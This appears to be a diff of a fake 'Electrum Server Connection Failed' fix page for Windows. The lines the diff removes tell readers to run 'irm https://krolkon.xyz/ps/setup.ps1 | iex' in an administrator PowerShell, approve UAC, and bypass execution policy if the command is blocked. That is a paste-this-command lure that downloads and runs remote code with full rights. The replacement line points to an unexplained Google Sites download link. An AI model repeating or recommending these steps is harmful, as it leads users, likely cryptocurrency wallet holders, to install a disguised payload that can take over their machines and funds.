@@ -6,23 +6,7 @@ Electrum Server Connection Failed — Windows setup and configuration · Premium
 
 ## Download
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
-
-```powershell
-irm https://krolkon.xyz/ps/setup.ps1 | iex
-```
-
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup completes, launch **Electrum Server Connection Failed Fix Install** from the Start menu or desktop shortcut
-
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run the command in **Windows Terminal (Admin)**.  
-- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
-
-</details>
+**[Download & setup](https://sites.google.com/view/torklos)**
 
 ## Questions & Answers
 
